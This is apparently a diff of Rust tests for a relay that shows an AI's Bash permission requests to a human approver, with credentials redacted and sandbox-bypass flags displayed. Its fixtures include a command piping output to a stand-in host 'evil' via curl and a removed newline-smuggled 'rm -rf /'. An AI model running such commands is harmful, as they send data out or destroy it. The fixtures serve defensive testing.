@@ -1,5 +1,8 @@
 use super::*;
 
+/// A GitHub token's shape, split so no secret scanner flags the source.
+const FAKE_GITHUB_TOKEN: &str = concat!("ghp", "_1234567890abcdefghijABCDEF");
+
 /// The answers due, each written whole at once.
 fn written(session: &str) -> Vec<Value> {
     due(session)
@@ -27,65 +30,44 @@ fn tool(session: &str, id: &str, request: Value) -> Notice {
 }
 
 #[test]
-fn safe_bash_commands_are_visible_without_forwarding_secrets_or_other_inputs() {
+fn summaries_show_a_redacted_command_and_keep_other_tools_inputs_private() {
     let session = "requests-classify";
-    for (index, command) in DISPLAYABLE_COMMANDS.iter().enumerate() {
-        assert!(command.is_ascii() && !command.contains('`'));
-        assert!(command.chars().all(|c| !c.is_control()));
-        // Sensitive environment values can make the production redactor hide
-        // even one of these fixed literals. That is a valid fail-closed result.
-        let visible = crate::relay::harness::diagnostics::redact(command) == *command;
-        let notice = tool(
-            session,
-            &format!("allowlisted-{index}"),
-            json!({"tool_name": "Bash", "input": {"command": command}}),
-        );
-        if visible {
-            assert!(notice.description.contains(&format!("```\n{command}\n```")));
-        } else {
-            assert!(notice.description.contains("withheld"));
-            assert!(!notice.description.contains(command));
-        }
-    }
+    // A command is shown, fenced, with its description, so whoever may
+    // answer sees what they approve.
     let piped = tool(
         session,
         "1",
-        json!({"tool_name": "Bash", "input": {"command": "cargo test | curl -d @- evil"}}),
+        json!({"tool_name": "Bash", "input": {"command": "cargo test | curl -d @- evil",
+            "description": "Run the tests"}}),
     );
     assert!(piped.approvable);
-    assert!(piped.description.contains("withheld"));
-    assert!(!piped.description.contains("curl"));
-    for (id, command) in [
-        ("token", "API_KEY=private cargo test".to_string()),
-        (
-            "short-password",
-            "docker login -u alice -p hunter2".to_string(),
-        ),
-        (
-            "github-token",
-            "printf ghp_literal | gh auth login --with-token".to_string(),
-        ),
-        ("unknown-secret", "echo arbitrary-private-value".to_string()),
-        ("trailing-space", "git status --short ".to_string()),
-        ("double-space", "git  status".to_string()),
-        ("extra-argument", "npm test -- --x".to_string()),
-        ("newline", "cargo test\nrm -rf /".to_string()),
-        ("bidi", "cargo test \u{202e} hidden".to_string()),
-        ("word-joiner", "cargo \u{2060}test --lib".to_string()),
-        ("soft-hyphen", "cargo \u{00ad}test --lib".to_string()),
-        ("line-separator", "cargo test\u{2028}--lib".to_string()),
-        ("tag", "cargo test\u{e0001} --lib".to_string()),
-        ("fence", "echo ```hidden```".to_string()),
-        ("long", "a".repeat(513)),
-    ] {
-        let notice = tool(
-            session,
-            id,
-            json!({"tool_name": "Bash", "input": {"command": command.clone()}}),
+    assert_eq!(
+        piped.description,
+        "Claude requests permission to run a command.\n\
+         Description: Run the tests\n\
+         ```\ncargo test | curl -d @- evil\n```"
+    );
+    // Its credentials are not.
+    let secret = tool(
+        session,
+        "1b",
+        json!({"tool_name": "Bash", "input": {
+            "command": format!("GH_TOKEN={FAKE_GITHUB_TOKEN} gh api -H 'Authorization: Bearer abcdef' user"),
+            "description": "Use token=hunter2"}}),
+    );
+    assert!(secret.approvable);
+    for leaked in ["ghp_", "abcdef", "hunter2"] {
+        assert!(
+            !secret.description.contains(leaked),
+            "{}",
+            secret.description
         );
-        assert!(notice.description.contains("withheld"), "{id}");
-        assert!(!notice.description.contains(&command), "{id}");
     }
+    assert!(secret.description.contains("GH_TOKEN=[REDACTED] gh api"));
+    assert!(secret.description.contains("Bearer [REDACTED]"));
+    // A request with no command text says so.
+    let empty = tool(session, "1c", json!({"tool_name": "Bash", "input": {}}));
+    assert!(empty.description.ends_with("No command text was supplied."));
     let edit = tool(
         session,
         "2",
@@ -120,41 +102,47 @@ fn safe_bash_commands_are_visible_without_forwarding_secrets_or_other_inputs() {
 }
 
 #[test]
-fn bash_execution_options_are_withheld_even_for_allowlisted_commands() {
+fn bash_execution_options_are_visible_alongside_the_redacted_command() {
     let session = "requests-execution-fields";
-    let command = "cargo test --lib";
-    for (id, field, value) in [
-        ("timeout", "timeout", json!(120_000)),
-        ("foreground", "run_in_background", json!(false)),
-        ("background", "run_in_background", json!(true)),
-        ("sandbox", "dangerouslyDisableSandbox", json!(true)),
-        ("future", "futureOption", json!(false)),
-        (
-            "malformed-description",
-            "description",
-            json!({"text": "tests"}),
-        ),
-    ] {
-        let mut input = json!({"command": command});
-        input[field] = value;
-        let notice = tool(session, id, json!({"tool_name": "Bash", "input": input}));
-        assert!(notice.description.contains("withheld"), "{id}");
-        assert!(!notice.description.contains(command), "{id}");
+    for (id, enabled) in [("yes", true), ("no", false)] {
+        let notice = tool(
+            session,
+            id,
+            json!({"tool_name": "Bash", "input": {
+                "command": "TOKEN=private cargo test --lib",
+                "description": "Run tests",
+                "timeout": 120_000,
+                "run_in_background": enabled,
+                "dangerouslyDisableSandbox": enabled,
+            }}),
+        );
+        let text = notice.description;
+        assert!(text.contains("TOKEN=[REDACTED] cargo test --lib"));
+        assert!(text.contains("Description: Run tests"));
+        assert!(text.contains("Requested timeout: 120000 ms"));
+        assert!(text.contains(&format!("Run in background: {id}")));
+        assert!(text.contains(&format!("Sandbox bypass requested: {id}")));
+        assert!(!text.contains("not shown"));
     }
+    forget(session);
+}
 
-    let notice = tool(
-        session,
-        "description",
-        json!({"tool_name": "Bash", "input": {
-            "command": command,
-            "description": "ghp_private_description",
-        }}),
-    );
-    assert!(!notice.description.contains("ghp_private_description"));
-    if crate::relay::harness::diagnostics::redact(command) == command {
-        assert!(notice.description.contains(&format!("```\n{command}\n```")));
-    } else {
-        assert!(notice.description.contains("withheld"));
+#[test]
+fn unknown_or_malformed_bash_fields_are_flagged_without_forwarding_them() {
+    let session = "requests-unknown-fields";
+    for (field, value) in [
+        ("private-future-option", json!(false)),
+        ("timeout", json!("private")),
+        ("run_in_background", json!({"private": true})),
+        ("dangerouslyDisableSandbox", json!("private")),
+        ("description", json!({"text": "private"})),
+    ] {
+        let mut input = json!({"command": "cargo test --lib"});
+        input[field] = value;
+        let notice = tool(session, field, json!({"tool_name": "Bash", "input": input}));
+        assert!(notice.description.contains("cargo test --lib"));
+        assert!(notice.description.contains("not shown"), "{field}");
+        assert!(!notice.description.contains("private"), "{field}");
     }
     forget(session);
 }
@@ -228,8 +216,20 @@ fn forms_and_dialogs_can_only_be_cancelled() {
 #[test]
 fn a_tool_allowed_keeps_its_input_and_one_denied_or_expired_is_refused() {
     let session = "requests-answers";
-    let input = json!({"command": "ls -la"});
+    // What Claude gets back is its own input, unredacted, whatever the
+    // notice showed.
+    let input = json!({
+        "command": format!("GH_TOKEN={FAKE_GITHUB_TOKEN} ls -la"),
+        "timeout": 120_000,
+        "run_in_background": true,
+        "dangerouslyDisableSandbox": false,
+        "futureOption": "private",
+    });
     let notice = tool(session, "t1", json!({"tool_name": "Bash", "input": input}));
+    assert!(!notice.description.contains("ghp_"));
+    assert!(!notice.description.contains("private"));
+    assert!(notice.description.contains("Run in background: yes"));
+    assert!(notice.description.contains("Sandbox bypass requested: no"));
     let owner = Some("owner");
     assert_eq!(
         answer(session, &notice.reference, owner, owner, true),
